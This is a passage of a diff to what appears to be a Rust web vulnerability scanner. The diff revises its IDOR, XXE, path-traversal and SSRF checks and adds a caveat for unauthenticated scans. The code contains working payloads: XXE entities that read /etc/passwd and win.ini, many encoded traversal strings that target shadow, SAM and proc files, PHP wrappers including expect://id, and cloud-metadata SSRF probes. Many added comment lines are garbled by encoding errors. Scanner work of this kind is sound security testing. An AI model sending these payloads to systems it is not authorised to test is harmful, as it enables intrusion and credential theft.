+    // posts, product pages) as with a real authorization bypass, so downgrade
+    // confidence and say so explicitly rather than reporting it as confirmed.
+    let idor_confidence = if has_auth_context { None } else { Some("low") };
+    let auth_caveat = if has_auth_context {
+        ""
+    } else {
+        " (no authenticated session was used for this scan, so this may simply be public sequential-ID content rather than an authorization bypass — verify manually)"
+    };
 
     // Param names that are likely to be object identifiers
     let id_params = [
@@ -2158,7 +3467,7 @@ async fn check_idor(
             break;
         }
 
-        // ── Path-segment IDOR (/users/123, /orders/456/items) ─────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Path-segment IDOR (/users/123, /orders/456/items) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         let path = url.path().to_string();
         let segs: Vec<&str> = path.split('/').filter(|s| !s.is_empty()).collect();
 
@@ -2222,19 +3531,33 @@ async fn check_idor(
                     String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_string();
 
                 if body_differs_meaningfully(&orig_body, &probe_body) {
-                    findings.push(finding(
+                    let mut idor_finding = finding(
                         rule,
                         &probe_url,
-                        Some(format!("path ID {orig_id} → {candidate_id}")),
+                        Some(format!("path ID {orig_id} -> {candidate_id}")),
                         "active probe",
                         format!(
-                            "IDOR: /{} returned 200 with distinct content (orig {}B, probe {}B) — \
-different object may be accessible without authorization",
+                            "IDOR: /{} returned 200 with distinct content (orig {}B, probe {}B) - different object may be accessible without authorization{}",
                             new_path,
                             orig_body.len(),
-                            probe_body.len()
+                            probe_body.len(),
+                            auth_caveat
                         ),
+                    );
+                    if let Some(conf) = idor_confidence {
+                        idor_finding.confidence = conf.to_string();
+                    }
+                    idor_finding.evidence_request = Some(format!(
+                        "Original: GET /{}\nProbe: GET {probe_url}",
+                        segs.join("/")
                     ));
+                    idor_finding.evidence_response = Some(format!(
+                        "Original -> 200, {}B\nProbe -> 200, {}B\n\n{}",
+                        orig_body.len(),
+                        probe_body.len(),
+                        sample(&probe_body, 2000)
+                    ));
+                    findings.push(idor_finding);
                     break 'urls;
                 }
             }
@@ -2246,7 +3569,7 @@ different object may be accessible without authorization",
             break;
         }
 
-        // ── Query-param IDOR (?id=123, ?order_id=456) ─────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Query-param IDOR (?id=123, ?order_id=456) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         let pairs: Vec<(String, String)> = url
             .query_pairs()
             .map(|(k, v)| (k.into_owned(), v.into_owned()))
@@ -2305,18 +3628,30 @@ different object may be accessible without authorization",
                     String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_string();
 
                 if body_differs_meaningfully(&orig_body, &probe_body) {
-                    findings.push(finding(
+                    let mut idor_finding = finding(
                         rule,
                         &probe_url,
-                        Some(format!("{key}={val} → {key}={candidate_id}")),
+                        Some(format!("{key}={val} -> {key}={candidate_id}")),
                         "active probe",
                         format!(
-                            "IDOR: {key}={candidate_id} returned 200 with distinct content \
-(orig {}B, probe {}B) — different object accessible without authorization",
+                            "IDOR: {key}={candidate_id} returned 200 with distinct content (orig {}B, probe {}B) - different object accessible without authorization{}",
                             orig_body.len(),
-                            probe_body.len()
+                            probe_body.len(),
+                            auth_caveat
                         ),
+                    );
+                    if let Some(conf) = idor_confidence {
+                        idor_finding.confidence = conf.to_string();
+                    }
+                    idor_finding.evidence_request =
+                        Some(format!("Original: GET {url}\nProbe: GET {probe_url}"));
+                    idor_finding.evidence_response = Some(format!(
+                        "Original -> 200, {}B\nProbe -> 200, {}B\n\n{}",
+                        orig_body.len(),
+                        probe_body.len(),
+                        sample(&probe_body, 2000)
                     ));
+                    findings.push(idor_finding);
                     break 'urls;
                 }
             }
@@ -2348,7 +3683,7 @@ fn body_differs_meaningfully(a: &str, b: &str) -> bool {
     snippet_a != snippet_b
 }
 
-// ── XXE probe ────────────────────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ XXE probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_xxe(
     client: &Client,
@@ -2359,7 +3694,7 @@ async fn check_xxe(
 ) -> Vec<ScanFinding> {
     let mut findings = Vec::new();
 
-    // Generic XXE payloads — Unix, Windows, SOAP-wrapped
+    // Generic XXE payloads Ã¢â‚¬â€ Unix, Windows, SOAP-wrapped
     let unix_payload =
         "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY f SYSTEM \"file:///etc/passwd\">]><r>&f;</r>";
     let win_payload   = "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY f SYSTEM \"file:///c:/windows/win.ini\">]><r>&f;</r>";
@@ -2507,7 +3842,7 @@ async fn check_xxe(
                     findings.push(finding(
                         rule, target, Some("DTD processing detected".into()), "active probe",
                         format!(
-                            "XXE (error-based): XML parser processes external entities — '{sig}' in response. \
+                            "XXE (error-based): XML parser processes external entities Ã¢â‚¬â€ '{sig}' in response. \
 Blind XXE via out-of-band channel likely exploitable."
                         ),
                     ));
@@ -2520,7 +3855,7 @@ Blind XXE via out-of-band channel likely exploitable."
     findings
 }
 
-// ── Path Traversal / LFI ─────────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ Path Traversal / LFI Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_path_traversal(
     client: &Client,
@@ -2533,40 +3868,40 @@ async fn check_path_traversal(
 
     // (payload, "unix"|"win"|"php"|"any")
     let payloads: &[(&str, &str)] = &[
-        // ── Unix basic ────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Unix basic Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("../etc/passwd", "unix"),
         ("../../etc/passwd", "unix"),
         ("../../../etc/passwd", "unix"),
         ("../../../../etc/passwd", "unix"),
         ("../../../../../etc/passwd", "unix"),
         ("/etc/passwd", "unix"),
-        // ── Single URL-encoding (%2F) ─────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Single URL-encoding (%2F) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("..%2F..%2F..%2F..%2Fetc%2Fpasswd", "unix"),
         ("%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd", "unix"),
         ("%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd", "unix"),
-        // ── Double URL-encoding (%252F) ───────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Double URL-encoding (%252F) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("..%252F..%252F..%252F..%252Fetc%252Fpasswd", "unix"),
         (
             "%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd",
             "unix",
         ),
-        // ── Overlong / Unicode slash bypasses ────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Overlong / Unicode slash bypasses Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("..%c0%af..%c0%af..%c0%af..%c0%afetc%c0%afpasswd", "unix"),
         (
             "..%ef%bc%8f..%ef%bc%8f..%ef%bc%8f..%ef%bc%8fetc%ef%bc%8fpasswd",
             "unix",
         ),
-        // ── Path obfuscation ─────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Path obfuscation Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("....//....//....//....//etc//passwd", "unix"),
         ("..././..././..././..././etc/passwd", "unix"),
         ("....\\//....\\//....\\//etc//passwd", "unix"),
         (".%2e/.%2e/.%2e/.%2e/etc/passwd", "unix"),
         ("%2e./%2e./%2e./%2e./etc/passwd", "unix"),
-        // ── Null-byte truncation (extension bypass) ───────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Null-byte truncation (extension bypass) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("../../../../etc/passwd%00", "unix"),
         ("../../../../etc/passwd%00.jpg", "unix"),
         ("../../../../etc/passwd\0.png", "unix"),
-        // ── Linux sensitive files ─────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Linux sensitive files Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("../../../../etc/shadow", "unix"),
         ("../../../../etc/hosts", "unix"),
         ("../../../../etc/issue", "unix"),
@@ -2574,7 +3909,7 @@ async fn check_path_traversal(
         ("../../../../proc/self/cmdline", "unix"),
         ("../../../../proc/version", "unix"),
         ("../../../../proc/net/tcp", "unix"),
-        // ── PHP stream wrappers ───────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ PHP stream wrappers Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "php://filter/convert.base64-encode/resource=/etc/passwd",
             "php",
@@ -2588,20 +3923,20 @@ async fn check_path_traversal(
             "php",
         ),
         ("expect://id", "php"),
-        // ── Windows basic ─────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Windows basic Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("../../../../windows/win.ini", "win"),
         ("..\\..\\..\\..\\windows\\win.ini", "win"),
         ("..%5C..%5C..%5C..%5Cwindows%5Cwin.ini", "win"),
-        // ── Windows double-encoding ───────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Windows double-encoding Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("..%255C..%255C..%255C..%255Cwindows%255Cwin.ini", "win"),
-        // ── Windows overlong backslash ────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Windows overlong backslash Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("..%c0%5c..%c0%5c..%c0%5cwindows%c0%5cwin.ini", "win"),
-        // ── Windows absolute paths ────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Windows absolute paths Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("C:\\windows\\win.ini", "win"),
         ("C:/windows/win.ini", "win"),
         ("C:\\boot.ini", "win"),
         ("..\\..\\..\\..\\boot.ini", "win"),
-        // ── Windows system files ──────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Windows system files Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         ("../../../../windows/system32/drivers/etc/hosts", "win"),
         ("../../../../windows/system32/config/SAM", "win"),
     ];
@@ -2639,7 +3974,7 @@ async fn check_path_traversal(
         "resource", "module", "cat", "lang", "locale", "layout", "action",
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
 
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
@@ -2661,10 +3996,7 @@ async fn check_path_traversal(
         }
     }
 
-    // Fallback: probe common file param names on base URL
-    for param in &file_param_names {
-        cases.push((base_url.clone(), vec![], (*param).to_string()));
-    }
+    append_common_param_cases(&mut cases, base_url, crawled_urls, &file_param_names, 8, 5);
     // Cap at 40 cases to avoid scan timeout
     cases.truncate(40);
 
@@ -2698,7 +4030,7 @@ async fn check_path_traversal(
                             break 'outer;
                         }
                     }
-                    // PHP wrapper — long base64 blob in response body
+                    // PHP wrapper Ã¢â‚¬â€ long base64 blob in response body
                     if *kind == "php" && status == 200 && php_b64_re.is_match(&body) {
                         findings.push(finding(
                             rule, &probe_url, Some(probe_key.clone()), "active probe",
@@ -2730,7 +4062,7 @@ async fn check_path_traversal(
     findings
 }
 
-// ── SSRF probe ───────────────────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ SSRF probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_ssrf(
     client: &Client,
@@ -2749,11 +4081,11 @@ async fn check_ssrf(
         "import", "upload", "download", "remote",
     ];
 
-    // ── SSRF probe table ───────────────────────────────────────────────────────
+    // Ã¢â€â‚¬Ã¢â€â‚¬ SSRF probe table Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
     // (inject_url, label, response_signatures, case_sensitive)
     // Ordered: highest-impact cloud metadata first, then localhost bypasses, then internal services
     let probes: &[(&str, &str, &[&str], bool)] = &[
-        // ── AWS IMDSv1 ────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ AWS IMDSv1 Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
